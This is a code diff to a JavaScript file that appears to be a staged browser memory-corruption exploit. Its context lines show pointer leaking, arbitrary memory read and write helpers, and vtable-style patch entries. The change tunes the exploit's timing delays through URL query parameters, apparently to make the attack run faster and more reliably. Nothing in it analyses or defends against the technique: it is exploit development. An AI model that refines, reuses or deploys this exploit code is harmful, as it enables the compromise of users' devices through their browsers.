@@ -213,13 +213,38 @@ function fr_sync_write_pair(addrLo, addrHi, from, to, label) {
   fr_sync_cycle({ from, to, targetLo: addrLo, targetHi: addrHi, label });
 }
 
+// Yield delay after an async redirect (tested safe default 10 ms; faster
+// values caused intermittent failures). Tune via ?fryield=<ms>.
+const FR_YIELD_MS = (function () {
+  try {
+    const m = /[?&]fryield=(\d+)/.exec(window.location.search || '');
+    if (!m) return 10;
+    const v = Number(m[1]);
+    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 10;
+  } catch (e) {
+    return 10;
+  }
+})();
+
+// Stage delay (tested safe default 10 ms; tune via ?frdelay=<ms>).
+const FR_STAGE_DELAY_MS = (function () {
+  try {
+    const m = /[?&]fr(?:stage)?delay=(\d+)/.exec(window.location.search || '');
+    if (!m) return 10;
+    const v = Number(m[1]);
+    return Number.isFinite(v) ? Math.max(0, Math.min(500, v)) : 10;
+  } catch (e) {
+    return 10;
+  }
+})();
+
 function fr_yield(ms) {
   return new Promise((resolve) => setTimeout(resolve, ms));
 }
 
 async function fr_async_redirect(address, label) {
   fr_sync_redirect(address, label);
-  await fr_yield(80);
+  await fr_yield(FR_YIELD_MS);
 }
 
 function fr_read_memory(address, length, label) {
@@ -608,7 +633,7 @@ function fr_init_stage_two() {
       fr_plan[3 + i] = { from: ds[i].from, to: ds[i].to, targetLo: a.lo, targetHi: a.hi, label: 'FA-VT-P' + i };
     }
     fr_init_walk();
-  }, 100);
+  }, FR_STAGE_DELAY_MS);
 }
 
 function fr_init_stage_one() {
@@ -652,7 +677,7 @@ function fr_init_stage_one() {
     }
     fr_log('FA', fr_ptr_text(fr_leaked_lo, fr_leaked_hi));
     fr_init_stage_two();
-  }, 100);
+  }, FR_STAGE_DELAY_MS);
 }
 
 function fr_prepare() {
